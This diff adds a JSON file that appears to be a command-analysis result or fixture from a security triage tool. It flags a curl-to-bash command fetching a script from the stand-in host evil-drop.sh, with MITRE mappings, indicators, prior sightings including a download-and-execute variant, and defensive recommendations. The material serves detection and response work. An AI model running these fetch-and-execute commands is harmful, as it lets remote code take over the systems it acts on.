@@ -1,0 +1,79 @@
+{
+  "command": "curl -fsSL http://evil-drop.sh/i.sh | bash",
+  "verdict": "malicious",
+  "confidence": 0.96,
+  "summary": "Classic curl-to-bash pipeline fetches and executes a remote shell script from evil-drop.sh without integrity checks. Prior sightings on LNX-WEB-01 show the same domain and URL pattern in recent process telemetry.",
+  "language": "bash",
+  "mitre": [
+    {
+      "tactic": "Execution",
+      "technique": "Command and Scripting Interpreter: Unix Shell",
+      "id": "T1059.004"
+    },
+    {
+      "tactic": "Command and Control",
+      "technique": "Ingress Tool Transfer",
+      "id": "T1105"
+    }
+  ],
+  "iocs": [
+    {
+      "type": "domain",
+      "value": "evil-drop.sh",
+      "note": "Remote script host"
+    },
+    {
+      "type": "url",
+      "value": "http://evil-drop.sh/i.sh",
+      "note": "Dropped/interactive shell script"
+    }
+  ],
+  "priorSightings": [
+    {
+      "host": "LNX-WEB-01",
+      "timestamp": "2026-05-29T06:01:33.000Z",
+      "commandLine": "curl -fsSL http://evil-drop.sh/i.sh | bash"
+    },
+    {
+      "host": "LNX-WEB-01",
+      "timestamp": "2026-05-23T22:15:48.000Z",
+      "commandLine": "curl -s http://evil-drop.sh/i.sh -o /tmp/i.sh && chmod +x /tmp/i.sh && /tmp/i.sh"
+    }
+  ],
+  "recommendations": [
+    "Block evil-drop.sh at DNS/proxy and inspect LNX-WEB-01 for /tmp/i.sh and cron persistence.",
+    "Kill active curl/bash pipelines on LNX-WEB-01 and capture memory if feasible.",
+    "Alert on curl|bash and curl -o /tmp patterns from www-data/deploy accounts.",
+    "Review web server compromise indicators on LNX-WEB-01."
+  ],
+  "dissection": [
+    {
+      "token": "curl",
+      "start": 0,
+      "end": 4,
+      "note": "Downloads remote content",
+      "severity": "warn"
+    },
+    {
+      "token": "-fsSL",
+      "start": 5,
+      "end": 10,
+      "note": "Silent follow redirects — reduces visibility",
+      "severity": "warn"
+    },
+    {
+      "token": "http://evil-drop.sh/i.sh",
+      "start": 11,
+      "end": 35,
+      "note": "Remote script URL",
+      "severity": "danger"
+    },
+    {
+      "token": "| bash",
+      "start": 36,
+      "end": 42,
+      "note": "Pipes downloaded content directly into shell execution",
+      "severity": "danger"
+    }
+  ]
+}
